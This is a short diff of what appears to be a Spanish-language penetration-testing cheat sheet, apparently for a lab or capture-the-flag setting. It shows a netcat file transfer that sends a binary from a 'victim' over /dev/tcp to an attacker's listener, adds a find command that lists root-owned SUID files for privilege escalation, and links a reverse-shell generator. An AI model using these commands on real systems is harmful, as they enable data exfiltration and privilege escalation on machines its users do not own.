@@ -36,6 +36,7 @@ Comandos útiles:
 - Transfencias de archivos con nc
      Desde víctima:  $ cat /usr/bin/reset_root > /dev/tcp/192.168.56.101/9002<br>
      Desde atacante: # nc -nlvp 9002 > reset_root
+- Ficheros con permisos de root: find / -type f -user root -perm /4000 2>/dev/null
 Working on:
   <a href="https://tex2e.github.io/reverse-shell-generator"></a>
 
